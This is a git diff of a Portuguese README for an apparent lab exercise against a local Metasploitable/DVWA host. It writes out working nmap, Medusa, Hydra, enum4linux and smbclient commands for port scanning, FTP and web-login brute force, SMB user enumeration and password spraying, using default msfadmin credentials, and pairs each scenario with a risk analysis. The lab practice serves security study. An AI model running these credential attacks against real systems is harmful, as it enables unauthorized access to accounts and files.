@@ -65,7 +65,9 @@ Cenário 1: Varredura por portas
 - Objetivo: Descobrir se há portas com pontencial risco de ataque.
 
 - Comando Utilizado:
+```
 	nmap -sV -o docs/varredura_porta.txt -p 21,22,80,445,139 192.168.56.102
+```
 	
 - Análise de Risco: Diversas portas expostas e abertas permitindo possiveis acessos indevidos.
 
@@ -76,15 +78,16 @@ Cenário 2: Ataque de Força Bruta em Serviço FTP (vsftpd)
 - Objetivo: Descobrir credenciais válidas testando combinações lista (wordlists) de usuários comuns contra uma lista de senhas comuns.
 
 - Comando Utilizado:
-	
-	Wordlist Usuários
+```	
+	Wordlist Usuários:
 		echo -e "user\nmsfadmin\nadmin\nroot" | tee wordlists/usuarios_comuns.txt
 	
-	Wordlist Senhas
+	Wordlist Senhas:
 		echo -e "password\nola123\n123456\nmsfadmin" | tee wordlists/senhas_fracas.txt
 	
-	Ataque
+	Ataque:
 		medusa -h 192.168.56.102 -U wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt -M ftp -t 4 | tee docs/resultados/force_brute_ftp_output.txt
+```
 
 - Análise de Risco: Serviços legados ou mal configurados que permitem autenticação via texto plano e carecem de limitação de tentativas tornam-se alvos fáceis para acesso não autorizado a arquivos confidenciais.
 
@@ -97,14 +100,18 @@ Cenário 3: Autenticação em Formulário Web (DVWA - Damn Vulnerable Web Applic
 - Abordagem 1 com Medusa: O módulo HTTP do Medusa permite mapear parâmetros específicos do formulário de login (como campos de usuário, senha e tokens de sessão estáticos) para validar credenciais em massa diretamente na interface web.
 
 - Comando Utilizado:
+```
 	medusa -h 192.168.56.102 -U wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt -M http \ -m PAGE:'/dvwa/login.php' \ -m FORM:'username="USER"&password="PASS"&Login=Login' \ -m 'FAIL=Login failed' -t 4 | tee docs/resultados/force_brute_http_Medusa-output.txt
+```
 
 - Análise de Risco: Na abordagem a cima, o Medusa se mostrou ineficaz pois resultou em falsos positivos
 
 - Abordagem 2 com Hydra: Fazer multithreading em formulários web, URIs ou autenticações baseadas em cabeçalho (como Basic/Digest)
 
 - Comando Utilizado:
+```
 	hydra -L wordlists/usuarios_comuns.txt -P wordlists/senhas_fracas.txt 192.168.56.102 http-form-post "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" | tee docs/resultados/force_brute_http_Hydra_output.txt
+```
 
 - Análise de Risco: Páginas de autenticação web sem proteção contra bots, ausência de CAPTCHA e sem limitação de taxa (Rate Limiting) expõem sistemas a ataques automatizados de adivinhação de senhas.
 
@@ -121,20 +128,28 @@ Cenário 4: Ataque em Cadeia — Enumeração SMB e Password Spraying
 - Comandos Utilizados:
 
 	- Enumeração via enum4linux:
+```
 		all:
 			enum4linux -a 192.168.56.102 | tee docs/resultados/enum4_alvo_output.txt
 		
 		userlist:
 			enum4linux -U 192.168.56.102 | grep -i "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 | tee wordlists/usuarios_alvo.txt
+```
 	
 	- Password Spraying via Medusa:
+```
 		medusa -h 192.168.56.102 -U wordlists/usuarios_alvo.txt -P wordlists/senhas_fracas.txt -M smbnt -t 2 | tee docs/resultados/spray_output.txt
+```
 	
 	- Testando acesso anonimo(nulidade) via smbclient:
+```
 		smbclient -L "//192.168.56.102" -N | tee docs/resultados/smb_null.txt
+```
 
 	- Testando acesso autenticado via smbclient:
+```
 		echo "msfadmin" | smbclient -L "//192.168.56.102" -U "msfadmin" | tee docs/resultados/smb_msfadmin.txt
+```
 
 - Análise de Risco: O password spraying é uma técnica evasiva perigosa porque evita disparar alertas de bloqueio por tentativas excessivas em uma única conta, distribuindo o risco por toda a organização.
 
